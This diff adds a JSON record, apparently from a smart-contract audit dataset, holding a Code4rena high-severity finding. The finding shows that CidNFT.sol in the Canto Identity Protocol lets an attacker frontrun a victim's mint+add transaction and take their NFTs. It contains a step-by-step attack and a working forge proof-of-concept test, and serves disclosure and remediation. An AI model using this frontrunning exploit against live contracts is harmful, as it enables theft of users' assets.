@@ -1,0 +1,99 @@
+{
+  "assignment": {
+    "category": "frontrunning_mev",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "frontrunning_mev.tx_ordering_dependence"
+    ],
+    "subcategory": "tx_ordering_dependence"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\n[CidNFT.sol#L147](https://github.com/code-423n4/2023-01-canto-identity/blob/main/src/CidNFT.sol#L147)<br>\n[CidNFT.sol#L165](https://github.com/code-423n4/2023-01-canto-identity/blob/main/src/CidNFT.sol#L165)<br>\n[CidNFT.sol#L237](https://github.com/code-423n4/2023-01-canto-identity/blob/main/src/CidNFT.sol#L237)\n\nHigh - an attacker can steal deposited NFTs from victims using the `mint()` + `add()` functionality in `CidNFT.sol`\n\n### Proof of Concept\n\nOne of the core features of CID Protocol is the ability for users to attach Subprotocol NFTs to their `CidNFT`. The `CidNFT` contract custodies these attached NFTs, and they are regarded as \"traits\" of the user.\n\nThe protocol currently includes functionality for a user to mint a `CidNFT` as their identity and then optionally add a subprotocol NFT to that `CidNFT` in the same transaction. This occurs in the `mint()` function of `CidNFT.sol`, which takes a byte array of `add()` parameters and includes a loop where `add()` can be repeatedly called with these parameters to attach subprotocol NFTs to the `CidNFT`.\n\n```\n\nfunction mint(bytes[] calldata _addList) external {\n    _mint(msg.sender, ++numMinted); \n    bytes4 addSelector = this.add.selector;\n    for (uint256 i = 0; i < _addList.length; ++i) {\n        (bool success /*bytes memory result*/, ) = address(this)\n            .delegatecall(abi.encodePacked(addSelector, _addList[i]));\n        if (!success) revert AddCallAfterMintingFailed(i);\n    }\n}\n```\n\nOne of the arguments for `add()` is the `_cidNFTID` to which the user would like to attach their outside NFT. However, `_cidNFTID` is specified in calldata to `mint()`, and there is no guarantee that the user is actually `add()`ing to the `CidNFT` that they just minted. There is only a check in `add()` that the user is either the owner or approved for that `CidNFT`.\n\n    function add(\n            uint256 _cidNFTID, // No guarantee that this is the CidNFT id that was just minted by the user\n            string calldata _subprotocolName,\n            uint256 _key,\n            uint256 _nftIDToAdd,\n            AssociationType _type\n        ) external {\n        ...............\n        if (\n            cidNFTOwner != msg.sender &&\n            getApproved[_cidNFTID] != msg.sender &&\n            !isApprovedForAll[cidNFTOwner][msg.sender]\n        ) revert NotAuthorizedForCIDNFT(msg.sender, _cidNFTID, cidNFTOwner);\n        ...............\n    }\n\nThis opens up the following attack:\n\n1.  Victim sends a transaction expecting to mint `CidNFT #100`, and includes calldata to `add()` their SubprotocolNFT to the token in the same tx\n2.  Attacker frontruns this transaction with a `mint()` with no `add()` parameters, receives `CidNFT #100`, and sets the victim as approved for that token\n3.  The victim's transaction begins execution, and they instead receive token #101, though their `add()` calldata still specifies token #100\n4.  The victim's `add()` call continues, and their SubprotocolNFT is registered to `CidNFT #100` and transferred to the `CidNFT` contract\n5.  The attacker can then either revoke approval to the victim for `CidNFT #100` or immediately call `remove()` to transfer the victim's SubprotocolNFT to themselves\n\nBelow is a forge test executing this attack. This should run if dropped into `CidNFT.t.sol`.\n\n    function testMaliciousMint() public {\n        uint256 cidTokenId = cidNFT.numMinted() + 1;\n        (uint256 subTokenId1, uint256 subTokenId2) = (1, 2);\n        (uint256 key1, uint256 key2) = (1, 2);\n\n        // user1 == attacker\n        // user2 == victim\n        // Frontrun the victim's mint by minting the cidNFT token they expect before them\n        vm.startPrank(user1);\n        cidNFT.mint(new bytes[](0));\n\n        // Set the victim (user2) as approved for the token user1 just minted\n        cidNFT.setApprovalForAll(user2, true);\n        vm.stopPrank();\n\n        // Mint user2 the subtokens that user1 wants to steal, approve the CidNFT contract\n        // for the subtokens, and prepare the addlist with the incorrect cidNFT token id\n        vm.startPrank(user2);\n        sub1.mint(user2, subTokenId1);\n        sub1.mint(user2, subTokenId2);\n        sub1.setApprovalForAll(address(cidNFT), true);\n\n        bytes[] memory addList = new bytes[](2);\n        addList[0] = abi.encode(\n            cidTokenId,\n            \"sub1\",\n            key1,\n            subTokenId1,\n            CidNFT.AssociationType.ORDERED\n        );\n        addList[1] = abi.encode(\n            cidTokenId,\n            \"sub1\",\n            key2,\n            subTokenId2,\n            CidNFT.AssociationType.ORDERED\n        );\n\n        // Mint user2 a new CidNFT and attach the subtokens to user1's CidNFT\n        cidNFT.mint(addList);\n        vm.stopPrank();\n\n        // Confirm that user1's CidNFT has the subtokens and can transfer them out\n        vm.startPrank(user1);\n        cidNFT.remove(\n            cidTokenId,\n            \"sub1\",\n            key1,\n            subTokenId1,\n            CidNFT.AssociationType.ORDERED\n        );\n        cidNFT.remove(\n            cidTokenId,\n            \"sub1\",\n            key2,\n            subTokenId2,\n            CidNFT.AssociationType.ORDERED\n        );\n        vm.stopPrank();\n\n        // Confirm that user1 now holds the subtokens\n        assertEq(cidNFT.ownerOf(cidTokenId), user1);\n        assertEq(cidNFT.ownerOf(cidTokenId + 1), user2);\n        assertEq(sub1.ownerOf(subTokenId1), user1);\n        assertEq(sub1.ownerOf(subTokenId2), user1);\n    }\n    ## Tools Used\n    Manual review\n\n    ## Recommended Mitigation Steps\n    - Enforce that the user can only `add()` to the CidNFT that they just minted rather than allowing for arbitrary IDs\n\n**[OpenCoreCH (Canto Identity) confirmed and commented](https://github.com/code-423n4/2023-01-canto-identity-findings/issues/67#issuecomment-1426123803):**\n > Great finding, will be fixed.\n\n\n\n***\n\n \n",
+    "contest_id": "212",
+    "contest_link": "https://code4rena.com/contests/2023-01-canto-identity-protocol-contest",
+    "contest_prize_txt": "$36,500 worth of CANTO",
+    "finders_count": 2,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 4,
+    "github_link": "https://github.com/code-423n4/2023-01-canto-identity-findings/issues/67",
+    "id": "8868",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "popular00"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "gzeon"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Front-Running"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "44",
+    "protocol_name": "Canto Identity Protocol",
+    "protocols_protocol": {
+      "name": "Canto Identity Protocol",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquid Staking"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Payments"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "h-01-attacker-can-frontrun-a-victims-mintadd-transaction-to-steal-nft-code4rena-canto-identity-protocol-canto-identity-protocol-contest-git",
+    "source_link": "https://code4rena.com/reports/2023-01-canto-identity",
+    "sponsor_link": "https://twitter.com/CantoIdentity",
+    "sponsor_name": "Canto Identity Protocol",
+    "summary": "\nThis bug report is about a vulnerability in the code of the CID Protocol, which allows an attacker to steal deposited NFTs from victims. The vulnerability occurs in the `mint()` function of the `CidNFT.sol` contract, which takes a byte array of `add()` parameters and includes a loop where `add()` can be repeatedly called with these parameters to attach subprotocol NFTs to the `CidNFT`. \n\nThe attacker can frontrun the victim's transaction by minting the CidNFT token they expect before them and setting the victim as approved for that token. The victim's transaction begins execution, and they instead receive token #101, though their `add()` calldata still specifies token #100. The victim's `add()` call continues, and their SubprotocolNFT is registered to `CidNFT #100` and transferred to the `CidNFT` contract, allowing the attacker to either revoke approval to the victim for `CidNFT #100` or immediately call `remove()` to transfer the victim's SubprotocolNFT to themselves.\n\nThe recommended mitigation step for this vulnerability is to enforce that the user can only `add()` to the CidNFT that they just minted rather than allowing for arbitrary IDs.",
+    "title": "[H-01] Attacker can frontrun a victim's `mint`+`add` transaction to steal NFT"
+  }
+}
